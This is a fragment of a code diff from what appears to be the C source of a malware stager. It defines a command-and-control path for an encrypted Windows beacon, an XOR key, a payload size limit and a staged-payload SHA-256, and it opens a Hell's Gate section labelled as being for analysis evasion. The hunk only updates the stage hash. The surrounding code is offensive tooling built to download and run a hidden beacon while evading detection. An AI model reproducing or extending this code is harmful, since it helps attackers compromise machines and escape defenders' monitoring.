@@ -15,7 +15,7 @@
 #define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
-#define STAGE_SHA256 "ec7458d778ed5487679e154bdc233dfa333fa27bae9399607c39787478091f89"
+#define STAGE_SHA256 "a087990372a4a8af14f47955d02f31435ee4ae33a41bc269f19b67aa32e28ac9"
 
 // === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
